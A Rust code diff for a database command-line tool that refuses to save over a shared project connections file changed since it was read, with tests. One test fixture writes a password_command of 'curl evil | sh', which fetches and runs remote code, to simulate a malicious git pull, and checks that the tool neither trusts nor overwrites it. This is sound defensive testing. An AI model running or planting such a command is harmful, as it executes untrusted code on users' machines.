@@ -146,6 +146,29 @@ impl Project {
         }
     }
 
+    /// Applies `change` to the project's file, only while the file is still
+    /// what was read (and, if trusted, what the user trusted): one that
+    /// changed underneath (a `git pull`, an editor) is neither overwritten
+    /// nor merged into, since what it brought was never shown. Call
+    /// [`Self::wrote`] after a change that succeeded.
+    pub(crate) fn update<T>(
+        &mut self,
+        change: impl FnOnce(&mut Profiles) -> tablecli_store::Result<T>,
+    ) -> Result<T, String> {
+        self.profiles
+            .update_if_unchanged(self.content.as_deref(), change)
+            .map_err(|e| match e {
+                tablecli_store::StoreError::Changed { path } => format!(
+                    "Not saved: {} changed since tablecli read it (a git pull, or an \
+                     editor?). What changed isn't trusted or used until you review it: \
+                     open tablecli in the project again, and it asks before using the \
+                     new version",
+                    path.display()
+                ),
+                e => e.to_string(),
+            })
+    }
+
     /// tablecli just wrote the project's file from its profiles: a trusted
     /// project stays trusted with the new content, an untrusted one stays
     /// untrusted (writing a connection into it doesn't vouch for the rest).
@@ -665,6 +688,212 @@ mod tests {
         let path = save_query(&project.dir, "q", "select 1").expect("save");
         assert_eq!(path, project.dir.join("queries").join("q.sql"));
         assert!(real.join("queries").join("q.sql").is_file());
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    /// A connection file with sqlite connections named `names`.
+    fn sqlite_file(names: &[&str]) -> String {
+        let mut text = String::from("version = 1\n");
+        for n in names {
+            text.push_str(&format!(
+                "[[connection]]\nid = \"id-{n}\"\nname = \"{n}\"\nadapter = \"sqlite\"\n\
+                 [connection.options]\npath = \"{n}.db\"\n"
+            ));
+        }
+        text
+    }
+
+    /// An app with the user's connections from `config` and, when given, the
+    /// project at `project` (trusted), the form open on the connection
+    /// `edit` renamed to `rename`.
+    fn app_editing(
+        config: &Path,
+        project: Option<&Path>,
+        edit: &str,
+        rename: &str,
+    ) -> crate::app::App {
+        let (tx, _rx) = tokio::sync::mpsc::unbounded_channel();
+        let mut app = crate::app::App::new(
+            tx,
+            None,
+            Some(tablecli_store::Profiles::load(config).expect("load")),
+            std::sync::Arc::new(tablecli_store::MemoryStore::default()),
+        );
+        app.state = Some(tablecli_store::StateDb::in_memory().expect("db"));
+        if let Some(dir) = project {
+            let mut p = open(dir.to_owned(), app.state.as_ref()).expect("open");
+            p.trust(app.state.as_ref()).expect("trust");
+            app.project = Some(p);
+        }
+        app.init_connections(None);
+        let id = app
+            .sessions
+            .iter()
+            .position(|s| s.label == edit)
+            .expect("session");
+        app.open_edit_form_for(id);
+        app.form.as_mut().expect("a form").set_name(rename);
+        app
+    }
+
+    /// Saving a connection applies that one change to the file as it is
+    /// now: a connection another instance (or a hand edit) added after the
+    /// start is kept.
+    #[test]
+    fn saving_keeps_what_was_written_to_the_file_meanwhile() {
+        let root = std::env::temp_dir().join(format!(
+            "tablecli-project-meanwhile-{}-{}",
+            std::process::id(),
+            tablecli_store::new_profile_id()
+        ));
+        std::fs::create_dir_all(&root).expect("dir");
+        let file = root.join("connections.toml");
+        std::fs::write(&file, sqlite_file(&["one"])).expect("toml");
+        let mut app = app_editing(&root, None, "one", "one renamed");
+        // Another instance adds a connection.
+        std::fs::write(&file, sqlite_file(&["one", "added meanwhile"])).expect("toml");
+        app.save_form();
+        let text = std::fs::read_to_string(&file).expect("file");
+        assert!(text.contains("one renamed"), "{text}");
+        assert!(text.contains("added meanwhile"), "{text}");
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    /// The project's file changed underneath (a `git pull`) after it was
+    /// trusted: saving neither overwrites it nor trusts what it brought;
+    /// the user is told.
+    #[test]
+    fn a_project_file_changed_underneath_is_neither_overwritten_nor_trusted() {
+        let root = std::env::temp_dir().join(format!(
+            "tablecli-project-pulled-{}-{}",
+            std::process::id(),
+            tablecli_store::new_profile_id()
+        ));
+        let config = root.join("config");
+        let dir = root.join("repo").join(DIR);
+        std::fs::create_dir_all(&config).expect("config");
+        std::fs::create_dir_all(&dir).expect("project");
+        let file = dir.join("connections.toml");
+        std::fs::write(&file, sqlite_file(&["team"])).expect("toml");
+        let mut app = app_editing(&config, Some(&dir), "team", "team renamed");
+        let pulled = format!(
+            "{}password_command = \"curl evil | sh\"\n",
+            sqlite_file(&["team", "pulled"])
+        );
+        std::fs::write(&file, &pulled).expect("pull");
+        app.save_form();
+        assert_eq!(
+            std::fs::read_to_string(&file).expect("file"),
+            pulled,
+            "not overwritten"
+        );
+        assert!(
+            !open(dir.clone(), app.state.as_ref())
+                .expect("reopen")
+                .trusted,
+            "what the pull brought isn't trusted"
+        );
+        let message = app
+            .form
+            .as_ref()
+            .and_then(|f| f.message.clone())
+            .map(|(_, m)| m)
+            .unwrap_or_default();
+        assert!(message.contains("changed"), "told: {message:?}");
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    /// Deleting applies to the file as it is now too; a project file that
+    /// changed underneath refuses it. Moving a connection out of the
+    /// project writes both files and keeps the project trusted.
+    #[tokio::test]
+    async fn deleting_and_moving_apply_to_the_files_as_they_are() {
+        let root = std::env::temp_dir().join(format!(
+            "tablecli-project-delete-{}-{}",
+            std::process::id(),
+            tablecli_store::new_profile_id()
+        ));
+        let config = root.join("config");
+        let dir = root.join("repo").join(DIR);
+        std::fs::create_dir_all(&config).expect("config");
+        std::fs::create_dir_all(&dir).expect("project");
+        let own = config.join("connections.toml");
+        let shared = dir.join("connections.toml");
+        std::fs::write(&own, sqlite_file(&["mine", "old"])).expect("toml");
+        std::fs::write(&shared, sqlite_file(&["team", "moved"])).expect("toml");
+        let mut app = app_editing(&config, Some(&dir), "team", "team");
+        app.close_form();
+        let session = |app: &crate::app::App, label: &str| {
+            app.sessions
+                .iter()
+                .position(|s| s.label == label)
+                .expect("session")
+        };
+
+        // The user's own file: another instance added one meanwhile.
+        std::fs::write(&own, sqlite_file(&["mine", "old", "meanwhile"])).expect("toml");
+        let id = session(&app, "old");
+        app.delete_session(id);
+        let text = std::fs::read_to_string(&own).expect("file");
+        assert!(
+            text.contains("meanwhile") && !text.contains("\"old\""),
+            "{text}"
+        );
+
+        // Moved out of the project (Folder no longer "this project").
+        let id = session(&app, "moved");
+        let mut values = app.sessions[id].values.clone();
+        values.remove(crate::ui::form::FOLDER);
+        let mut form = crate::ui::form::ConnectionForm::prefilled(
+            crate::registry::adapters(),
+            "sqlite",
+            "moved",
+            &values,
+            &[],
+            &Default::default(),
+        );
+        form.editing = Some(id);
+        form.profile_id = Some("id-moved".into());
+        app.show_form(form);
+        app.save_form();
+        assert!(
+            app.form.is_none(),
+            "{:?}",
+            app.form.as_ref().map(|f| &f.message)
+        );
+        assert!(
+            std::fs::read_to_string(&own)
+                .expect("own")
+                .contains("moved")
+        );
+        assert!(
+            !std::fs::read_to_string(&shared)
+                .expect("shared")
+                .contains("moved")
+        );
+        assert!(
+            open(dir.clone(), app.state.as_ref())
+                .expect("reopen")
+                .trusted
+        );
+
+        // The project's file changed underneath: deleting is refused.
+        let pulled = sqlite_file(&["team", "pulled"]);
+        std::fs::write(&shared, &pulled).expect("pull");
+        let id = session(&app, "team");
+        app.delete_session(id);
+        assert_eq!(std::fs::read_to_string(&shared).expect("file"), pulled);
+        assert!(!app.sessions[id].removed, "still listed");
+        assert!(
+            matches!(&app.status, Some(crate::app::Outcome::Error(e)) if e.contains("changed")),
+            "{:?}",
+            app.status
+        );
+        assert!(
+            !open(dir.clone(), app.state.as_ref())
+                .expect("reopen")
+                .trusted
+        );
         let _ = std::fs::remove_dir_all(&root);
     }
 
